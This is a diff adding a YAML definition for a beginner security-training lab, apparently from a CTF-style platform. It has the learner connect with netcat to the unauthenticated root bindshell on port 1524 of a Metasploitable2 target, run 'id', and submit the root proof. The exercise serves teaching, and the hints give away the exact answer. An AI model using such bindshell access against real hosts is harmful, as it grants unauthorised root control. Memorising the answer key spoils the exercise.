@@ -1,0 +1,62 @@
+id: bindshell-02-root-shell-proof
+name: Bindshell 02 · Root Shell Proof
+version: 1.0.0
+category: network-security
+difficulty: beginner
+estimated_minutes: 15
+description: Send id to the exposed bindshell and submit the root identity proof.
+environment:
+  provider: libvirt
+  target_image: redrabbit-metasploitable2
+learning_goals:
+- Interact with an unauthenticated bindshell over TCP.
+- Run id through the shell.
+- Submit the uid and gid proof line.
+suggested_commands:
+- label: Run id through the bindshell
+  command: printf 'id\n' | nc -w 2 {host} {port_1524}
+  description: Send id to the bindshell listener and read the output.
+objectives:
+- id: identify-service
+  internal: true
+  title: Confirm the Bindshell service
+  description: Verify that target TCP port 1524 is reachable on the target.
+  xp: 10
+  validation:
+    type: service_check
+    port: 1524
+- id: submit-answer
+  title: Submit root shell proof
+  description: Send id to the bindshell and submit the uid and gid portion of the output.
+  xp: 45
+  validation:
+    type: flag_check
+    flag_sha256: 557ec02925b1c363772853c8c0679ab5c89ef1ad2b86ebe60c8bbe35a55c8b46
+hints:
+- level: 1
+  objective_id: null
+  text: Run the printf | nc command from the lesson against the forwarded bindshell port.
+- level: 2
+  objective_id: null
+  text: Submit the uid and gid portion before groups=...
+- level: 3
+  objective_id: null
+  text: 'Submit exactly: uid=0(root) gid=0(root)'
+lessons:
+- id: root-proof
+  title: 01 · Run id through the bindshell
+  summary: Send a command to the unauthenticated root shell.
+  blocks:
+  - type: text
+    content: A bindshell is a shell already listening on a TCP port with no authentication. Sending id proves the listener
+      executes commands as root, which is a critical backdoor/misconfiguration finding.
+  - type: command
+    label: Run id through the bindshell
+    command: printf 'id\n' | nc -w 2 {host} {port_1524}
+    description: Send id to the forwarded bindshell port and read the reply.
+    expected_output: root@metasploitable:/# uid=0(root) gid=0(root) groups=0(root)
+    note: The prompt precedes the command output on the same line.
+  - type: callout
+    tone: info
+    title: Submit your answer
+    content: Submit the uid and gid proof exactly as uid=0(root) gid=0(root).
